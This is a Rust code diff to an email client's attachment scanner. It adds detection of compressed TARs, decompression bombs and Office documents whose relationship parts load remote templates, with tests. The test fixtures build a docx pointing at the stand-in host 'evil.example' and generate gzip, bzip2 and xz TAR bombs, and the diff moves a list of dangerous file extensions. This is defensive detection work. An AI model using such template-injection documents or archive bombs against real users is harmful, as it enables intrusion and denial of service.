@@ -22,7 +22,10 @@ use fluxmail_proto::{
 };
 use sha2::{Digest, Sha256};
 
-use crate::mail_security::{is_dangerous_attachment, sanitize_filename};
+use crate::{
+    attachment_preview::{Codec, decode_text_bytes, tar_stream},
+    mail_security::{is_dangerous_attachment, is_dangerous_extension, sanitize_filename},
+};
 
 /// Hard cap on archive entries scanned during static inspection.
 pub(crate) const MAX_ARCHIVE_ENTRIES: usize = 5_000;
@@ -36,6 +39,12 @@ const MAX_COMPRESSION_RATIO: u64 = 100;
 const STEGO_TRAILING_THRESHOLD: usize = 512;
 /// Threshold for flagging oversized PNG text/private chunks.
 const PNG_SUSPICIOUS_CHUNK_BYTES: usize = 64 * 1024;
+/// What is read of all the relationship parts of one archive, packed and
+/// unpacked together: any number of them may name one piece of data.
+const MAX_RELS_BYTES: u64 = 8 * 1024 * 1024;
+/// How far a TAR is unpacked: the files in it, and a header and padding for
+/// each.
+pub(crate) const MAX_TAR_BYTES: u64 = MAX_ARCHIVE_TOTAL_BYTES + 8 * 1024 * 1024;
 
 /// The detector of the finding that stands for an inspector of an extension
 /// that failed or never answered.
@@ -215,6 +224,21 @@ pub(crate) fn sniff_magic_mime(bytes: &[u8]) -> Option<&'static str> {
     if bytes.starts_with(b"7z\xBC\xAF\x27\x1C") {
         return Some("application/x-7z-compressed");
     }
+    if bytes.starts_with(b"BZh") && bytes.get(4..10) == Some(b"1AY&SY") {
+        return Some("application/x-bzip2");
+    }
+    if bytes.starts_with(b"\xFD7zXZ\0") {
+        return Some("application/x-xz");
+    }
+    if bytes.starts_with(&[0x28, 0xB5, 0x2F, 0xFD]) {
+        return Some("application/zstd");
+    }
+    if bytes.starts_with(b"8BPS\0\x01") {
+        return Some("image/vnd.adobe.photoshop");
+    }
+    if bytes.starts_with(b"qoif") {
+        return Some("image/qoi");
+    }
     if bytes.starts_with(b"Rar!\x1A\x07") {
         return Some("application/vnd.rar");
     }
@@ -269,7 +293,7 @@ pub(crate) fn inspect_attachment_metadata(attachment: &Attachment) -> Attachment
         });
     }
     let ext = file_extension(Some(&safe.name));
-    if is_dangerous_attachment(attachment) || is_extended_dangerous_ext(ext.as_deref()) {
+    if is_dangerous_attachment(attachment) {
         report.push(AttachmentFinding {
             kind: AttachmentThreatKind::ExecutableOrScript,
             level: AttachmentRiskLevel::HighRisk,
@@ -321,7 +345,7 @@ pub(crate) fn inspect_attachment_bytes(
         Payload::Pdf => inspect_pdf_security(bytes, &mut report),
         Payload::Rtf => inspect_rtf_security(bytes, &mut report),
         Payload::Svg => inspect_svg_security(bytes, &mut report),
-        Payload::Tar(gzip) if !is_partial => inspect_tar_security(bytes, gzip, &mut report),
+        Payload::Tar(codec) if !is_partial => inspect_tar_security(bytes, codec, &mut report),
         Payload::Zip(_) | Payload::Tar(_) | Payload::OtherArchive | Payload::Simple => {}
     }
     if !is_partial && let Some(check) = image {
@@ -362,7 +386,7 @@ enum Payload {
     Pdf,
     Rtf,
     Svg,
-    Tar(bool),
+    Tar(Option<Codec>),
     OtherArchive,
 }
 
@@ -389,6 +413,15 @@ fn classify(attachment: &Attachment, bytes: &[u8]) -> Inspection {
         check_type_mismatch(magic, &declared_mime, ext.as_deref(), &mut report);
     }
 
+    // What is packed may be a TAR, whatever its name says.
+    let codec = match detected {
+        Some("application/gzip") => Some(Codec::Gzip),
+        Some("application/x-bzip2") => Some(Codec::Bzip2),
+        Some("application/x-xz") => Some(Codec::Xz),
+        Some("application/zstd") => Some(Codec::Zstd),
+        _ => None,
+    };
+
     // Macro / active payload checks by real or declared format.
     let payload = if detected == Some("application/zip") || is_zip_based_ext(ext.as_deref()) {
         Payload::Zip(ext)
@@ -407,10 +440,10 @@ fn classify(attachment: &Attachment, bytes: &[u8]) -> Inspection {
     {
         Payload::Svg
     } else if detected == Some("application/x-tar")
-        || detected == Some("application/gzip")
+        || codec.is_some()
         || matches!(ext.as_deref(), Some("tar" | "tgz" | "gz"))
     {
-        Payload::Tar(detected == Some("application/gzip"))
+        Payload::Tar(codec)
     } else if matches!(
         detected,
         Some("application/x-7z-compressed" | "application/vnd.rar")
@@ -773,6 +806,7 @@ fn inspect_zip_security(bytes: &[u8], ext: Option<&str>, report: &mut Attachment
     let mut nested_danger: Option<String> = None;
     let mut macro_entry: Option<String> = None;
     let mut external_rel: Option<String> = None;
+    let mut rels_left = MAX_RELS_BYTES;
     let is_office = matches!(
         ext,
         Some("docx" | "docm" | "xlsx" | "xlsm" | "pptx" | "pptm" | "odt" | "ods" | "ofd")
@@ -780,6 +814,13 @@ fn inspect_zip_security(bytes: &[u8], ext: Option<&str>, report: &mut Attachment
 
     for idx in 0..count {
         let Ok(file) = archive.by_index_raw(idx) else {
+            // A relationship part that cannot be reached cannot be read.
+            if external_rel.is_none()
+                && let Some(name) = archive.name_for_index(idx)
+                && is_relationships(&entry_path(name))
+            {
+                external_rel = Some(name.to_owned());
+            }
             continue;
         };
         let raw_name = file.name().to_owned();
@@ -815,7 +856,7 @@ fn inspect_zip_security(bytes: &[u8], ext: Option<&str>, report: &mut Attachment
             return;
         }
 
-        let lower = raw_name.to_ascii_lowercase();
+        let lower = entry_path(&raw_name);
         if lower.ends_with("vbaproject.bin")
             || lower.ends_with("vbadata.xml")
             || lower.contains("/macrosheets/")
@@ -827,7 +868,7 @@ fn inspect_zip_security(bytes: &[u8], ext: Option<&str>, report: &mut Attachment
 
         if !is_office {
             let entry_ext = file_extension(Some(&raw_name));
-            if is_extended_dangerous_ext(entry_ext.as_deref())
+            if entry_ext.as_deref().is_some_and(is_dangerous_entry)
                 || is_macro_enabled_ext(entry_ext.as_deref())
                 || has_deceptive_double_extension(&raw_name)
             {
@@ -837,26 +878,14 @@ fn inspect_zip_security(bytes: &[u8], ext: Option<&str>, report: &mut Attachment
         drop(file);
 
         // Inspect OOXML relationship files for external templates / targets.
-        if lower.ends_with(".rels")
-            && external_rel.is_none()
-            && let Ok(mut entry) = archive.by_index(idx)
-            && entry.size() <= 256 * 1024
-        {
-            let mut rel_buf = Vec::new();
-            entry
-                .by_ref()
-                .take(256 * 1024)
-                .read_to_end(&mut rel_buf)
-                .ok();
-            if let Ok(xml) = std::str::from_utf8(&rel_buf)
-                && xml.contains(r#"TargetMode="External""#)
-                && (xml.contains("attachedTemplate")
-                    || xml.contains("oleObject")
-                    || xml.contains("externalLink")
-                    || xml.contains("frame"))
-            {
-                external_rel = Some(raw_name);
+        if external_rel.is_none()
+            && is_relationships(&lower)
+            && match archive.by_index(idx) {
+                Ok(part) => loads_from_outside(part, &mut rels_left),
+                Err(_) => true,
             }
+        {
+            external_rel = Some(raw_name);
         }
     }
 
@@ -899,13 +928,67 @@ fn inspect_zip_security(bytes: &[u8], ext: Option<&str>, report: &mut Attachment
     }
 }
 
-fn inspect_tar_security(bytes: &[u8], gzipped: bool, report: &mut AttachmentSecurityReport) {
-    let reader: Box<dyn Read> = if gzipped {
-        Box::new(flate2::read::GzDecoder::new(Cursor::new(bytes)))
-    } else {
-        Box::new(Cursor::new(bytes))
+/// The path of an archive entry as it is matched: some tools write `\` between
+/// folders.
+fn entry_path(name: &str) -> String {
+    let mut path = name.replace('\\', "/");
+    path.make_ascii_lowercase();
+    path
+}
+
+fn is_relationships(path: &str) -> bool {
+    path.contains("_rels/") && path.ends_with(".rels")
+}
+
+/// Whether a relationship part makes opening its document load something from
+/// elsewhere. One that cannot be read, or is more than is `left` to read of
+/// them all, is taken to.
+fn loads_from_outside(part: zip::read::ZipFile<'_, impl Read>, left: &mut u64) -> bool {
+    let Some(room) = left.checked_sub(part.compressed_size()) else {
+        return true;
     };
-    let mut archive = tar::Archive::new(reader);
+    let mut rels = Vec::new();
+    // Reading to the end is what checks the CRC.
+    if part
+        .take(room.saturating_add(1))
+        .read_to_end(&mut rels)
+        .is_err()
+    {
+        return true;
+    }
+    let Some(rest) = u64::try_from(rels.len())
+        .ok()
+        .and_then(|read| room.checked_sub(read))
+    else {
+        return true;
+    };
+    *left = rest;
+    let (xml, _) = decode_text_bytes(&rels, false);
+    let Ok(document) = roxmltree::Document::parse(&xml) else {
+        return true;
+    };
+    document.descendants().any(|node| {
+        node.tag_name().name() == "Relationship"
+            && node.attribute("TargetMode") == Some("External")
+            && node.attribute("Type").is_some_and(|kind| {
+                [
+                    "attachedTemplate",
+                    "oleObject",
+                    "externalLink",
+                    "frame",
+                    "subDocument",
+                ]
+                .iter()
+                .any(|loaded| kind.contains(loaded))
+            })
+    })
+}
+
+fn inspect_tar_security(bytes: &[u8], codec: Option<Codec>, report: &mut AttachmentSecurityReport) {
+    let Ok(mut reader) = tar_stream(bytes, codec) else {
+        return;
+    };
+    let mut archive = tar::Archive::new(&mut reader);
     let Ok(entries) = archive.entries() else {
         return;
     };
@@ -958,11 +1041,21 @@ fn inspect_tar_security(bytes: &[u8], gzipped: bool, report: &mut AttachmentSecu
             return;
         }
         let ext = file_extension(Some(&path_str));
-        if is_extended_dangerous_ext(ext.as_deref()) || is_macro_enabled_ext(ext.as_deref()) {
+        if ext.as_deref().is_some_and(is_dangerous_entry) || is_macro_enabled_ext(ext.as_deref()) {
             nested_danger.get_or_insert(path_str);
         }
     }
 
+    if reader.limit() == 0 {
+        report.push(AttachmentFinding {
+            kind: AttachmentThreatKind::ArchiveHazard,
+            level: AttachmentRiskLevel::HighRisk,
+            detector: "builtin.tar.size".to_owned(),
+            summary: "TAR archive exceeds safe decompression size limit.".to_owned(),
+            detail: None,
+        });
+        report.block_preview = true;
+    }
     if let Some(entry) = nested_danger {
         report.push(AttachmentFinding {
             kind: AttachmentThreatKind::ArchiveHazard,
@@ -1296,6 +1389,13 @@ fn file_extension(name: Option<&str>) -> Option<String> {
     (!ext.is_empty()).then(|| ext.to_ascii_lowercase())
 }
 
+/// Whether an archive with a file of the lowercase extension `ext` is worth a
+/// warning. Program sources are not: archives of code are full of them, and one
+/// taken out still asks before it opens.
+fn is_dangerous_entry(ext: &str) -> bool {
+    is_dangerous_extension(ext) && !matches!(ext, "py" | "pl" | "rb")
+}
+
 fn has_deceptive_double_extension(name: &str) -> bool {
     let parts: Vec<&str> = name.split('.').collect();
     if parts.len() < 3 {
@@ -1327,57 +1427,15 @@ fn has_deceptive_double_extension(name: &str) -> bool {
             | "mp3"
             | "mp4"
     );
-    prev_looks_benign && is_extended_dangerous_ext(Some(&last))
-}
-
-fn is_extended_dangerous_ext(ext: Option<&str>) -> bool {
-    matches!(
-        ext,
-        Some(
-            "exe"
-                | "dll"
-                | "bat"
-                | "cmd"
-                | "com"
-                | "scr"
-                | "msi"
-                | "msp"
-                | "sh"
-                | "command"
-                | "app"
-                | "dmg"
-                | "pkg"
-                | "iso"
-                | "img"
-                | "vhd"
-                | "vhdx"
-                | "js"
-                | "jse"
-                | "vbs"
-                | "vbe"
-                | "wsf"
-                | "wsh"
-                | "ps1"
-                | "psm1"
-                | "jar"
-                | "apk"
-                | "hta"
-                | "chm"
-                | "lnk"
-                | "url"
-                | "scf"
-                | "pif"
-                | "cpl"
-                | "msc"
-                | "reg"
-        )
-    )
+    prev_looks_benign && is_dangerous_extension(&last)
 }
 
 fn is_macro_enabled_ext(ext: Option<&str>) -> bool {
     matches!(
         ext,
-        Some("docm" | "dotm" | "xlsm" | "xltm" | "xlam" | "pptm" | "potm" | "ppsm")
+        Some(
+            "docm" | "dotm" | "xlsm" | "xltm" | "xlam" | "xlsb" | "pptm" | "potm" | "ppsm" | "ppam"
+        )
     )
 }
 
@@ -1481,6 +1539,21 @@ mod tests {
     }
 
     #[test]
+    fn an_archive_of_source_code_is_ordinary_but_one_of_programs_is_not() {
+        for (entry, allowed) in [("src/main.py", true), ("setup.exe", false)] {
+            let mut zip = zip::ZipWriter::new(std::io::Cursor::new(Vec::new()));
+            zip.start_file(entry, zip::write::SimpleFileOptions::default())
+                .unwrap();
+            zip.write_all(b"print(1)").unwrap();
+            let bytes = zip.finish().unwrap().into_inner();
+            let report =
+                inspect_attachment_bytes(&att("code.zip", "application/zip"), &bytes, false);
+            let decision = evaluate_action(&report, AttachmentAction::Save);
+            assert_eq!(decision == PolicyDecision::Allow, allowed, "{entry}");
+        }
+    }
+
+    #[test]
     fn detects_disguised_pe_executable_as_pdf() {
         let a = att("invoice.pdf", "application/pdf");
         let report = inspect_attachment_bytes(&a, b"MZ\x90\x00\x03\x00\x00\x00", false);
@@ -1561,6 +1634,162 @@ mod tests {
                 .iter()
                 .any(|f| f.kind == AttachmentThreatKind::ActiveMacro)
         );
+    }
+
+    #[test]
+    fn a_remote_template_is_found_however_the_relationship_is_written() {
+        let single_quoted = "<Relationships><Relationship Type='http://x/attachedTemplate' \
+             Target='https://evil.example/t.dotm' TargetMode = 'External'/></Relationships>";
+        let utf16: Vec<u8> = std::iter::once(0xFEFF)
+            .chain(single_quoted.encode_utf16())
+            .flat_map(u16::to_le_bytes)
+            .collect();
+        let padded = format!("{single_quoted}{}", " ".repeat(5 * 1024 * 1024));
+        for rels in [single_quoted.as_bytes(), &utf16, padded.as_bytes()] {
+            let mut zw = zip::ZipWriter::new(Cursor::new(Vec::new()));
+            let opts = zip::write::SimpleFileOptions::default()
+                .compression_method(zip::CompressionMethod::Stored);
+            zw.start_file("word/_rels/settings.xml.rels", opts).unwrap();
+            zw.write_all(rels).unwrap();
+            let bytes = zw.finish().unwrap().into_inner();
+            let report = inspect_attachment_bytes(&att("contract.docx", ""), &bytes, false);
+            assert_eq!(
+                evaluate_action(&report, AttachmentAction::OpenExternal),
+                PolicyDecision::Confirm,
+                "{} bytes",
+                rels.len()
+            );
+        }
+    }
+
+    /// A docx holding `parts`, deflated.
+    fn docx(parts: &[(&str, &[u8])]) -> Vec<u8> {
+        let mut zip = zip::ZipWriter::new(Cursor::new(Vec::new()));
+        for (name, content) in parts {
+            zip.start_file(*name, zip::write::SimpleFileOptions::default())
+                .unwrap();
+            zip.write_all(content).unwrap();
+        }
+        zip.finish().unwrap().into_inner()
+    }
+
+    fn opening(name: &str, bytes: &[u8]) -> PolicyDecision {
+        let report = inspect_attachment_bytes(&att(name, ""), bytes, false);
+        evaluate_action(&report, AttachmentAction::OpenExternal)
+    }
+
+    #[test]
+    fn a_relationship_part_that_cannot_be_read_is_taken_to_load_something() {
+        let benign: &[u8] = b"<Relationships/>";
+        let name = "word/_rels/settings.xml.rels";
+        let mut zip = zip::ZipWriter::new(Cursor::new(Vec::new()));
+        zip.start_file(
+            name,
+            zip::write::SimpleFileOptions::default()
+                .compression_method(zip::CompressionMethod::Stored),
+        )
+        .unwrap();
+        zip.write_all(benign).unwrap();
+        let whole = zip.finish().unwrap().into_inner();
+        assert_eq!(opening("a.docx", &whole), PolicyDecision::Allow);
+
+        let at = |signature: &[u8]| {
+            whole
+                .windows(signature.len())
+                .position(|window| window == signature)
+                .unwrap()
+        };
+        let central = at(b"PK\x01\x02");
+        let broken = |places: &[(usize, u8)]| {
+            let mut bytes = whole.clone();
+            for &(at, byte) in places {
+                bytes[at] = byte;
+            }
+            bytes
+        };
+        for (what, bytes) in [
+            // The content no longer has the CRC the directory records.
+            ("checksum", broken(&[(at(benign) + 1, b'r')])),
+            // Deflate64, which is not unpacked here.
+            ("method", broken(&[(8, 9), (central + 10, 9)])),
+            ("local header", broken(&[(0, 0)])),
+        ] {
+            assert_eq!(opening("a.docx", &bytes), PolicyDecision::Confirm, "{what}");
+        }
+    }
+
+    #[test]
+    fn a_relationship_part_is_found_between_backslashes() {
+        let template: &[u8] = b"<Relationships><Relationship Type=\"http://x/attachedTemplate\" \
+            Target=\"https://evil.example/t.dotm\" TargetMode=\"External\"/></Relationships>";
+        let bytes = docx(&[("word\\_rels\\settings.xml.rels", template)]);
+        assert_eq!(opening("a.docx", &bytes), PolicyDecision::Confirm);
+    }
+
+    #[test]
+    fn relationship_parts_are_read_only_so_far_all_together() {
+        // A million bytes each, too few for the ratio of one entry to count.
+        let part = format!(
+            "<Relationships>{}</Relationships>",
+            " ".repeat(1_000_000 - 31)
+        )
+        .into_bytes();
+        assert_eq!(part.len(), 1_000_000);
+        let names: Vec<String> = (0..9).map(|n| format!("a/_rels/{n}.rels")).collect();
+        let parts: Vec<(&str, &[u8])> = names.iter().map(|name| (&**name, &part[..])).collect();
+        assert_eq!(opening("a.docx", &docx(&parts[..8])), PolicyDecision::Allow);
+        assert_eq!(opening("a.docx", &docx(&parts)), PolicyDecision::Confirm);
+    }
+
+    #[test]
+    fn add_ins_and_binary_workbooks_may_carry_macros() {
+        for name in ["tools.ppam", "book.xlsb"] {
+            assert_eq!(opening(name, b""), PolicyDecision::Confirm, "{name}");
+        }
+    }
+
+    #[test]
+    fn a_tar_name_too_large_to_hold_stops_the_inspection() {
+        let size = MAX_TAR_BYTES + 8 * 1024 * 1024;
+        let mut header = tar::Header::new_gnu();
+        header.set_entry_type(tar::EntryType::GNULongName);
+        header.set_size(size);
+        header.set_cksum();
+        let gzip = {
+            let mut encoder =
+                flate2::write::GzEncoder::new(Vec::new(), flate2::Compression::fast());
+            encoder.write_all(header.as_bytes()).unwrap();
+            std::io::copy(&mut std::io::repeat(0).take(size), &mut encoder).unwrap();
+            encoder.finish().unwrap()
+        };
+        let bzip2 = {
+            let mut encoder = bzip2::write::BzEncoder::new(Vec::new(), bzip2::Compression::fast());
+            encoder.write_all(header.as_bytes()).unwrap();
+            std::io::copy(&mut std::io::repeat(0).take(size), &mut encoder).unwrap();
+            encoder.finish().unwrap()
+        };
+
+        for (name, bomb) in [("logs.tar.gz", gzip), ("logs.tar.bz2", bzip2)] {
+            let report = inspect_attachment_bytes(&att(name, ""), &bomb, false);
+            assert!(report.block_preview, "{name}");
+        }
+    }
+
+    #[test]
+    fn an_xz_tar_is_held_to_the_limits_of_a_tar() {
+        // The header of a 300 MiB file and two empty blocks, made by `xz`.
+        let bytes = {
+            use base64::Engine as _;
+            base64::engine::general_purpose::STANDARD
+                .decode(
+                    "/Td6WFoAAATm1rRGAgAhARYAAAB0L+Wj4AX/ADddADEaSRWQMsJAgUsBVRU6NLVGTH4DW8OeaD92\
+                     ukopUKlgb5PbeltKHU+JPQR/WE+2yb0QE6ubTwAAAGPafTjwwVzkAAFTgAwAAACuoX+yscRn+wIA\
+                     AAAABFla",
+                )
+                .unwrap()
+        };
+        let report = inspect_attachment_bytes(&att("logs.tar.xz", ""), &bytes, false);
+        assert!(report.block_preview);
     }
 
     #[test]
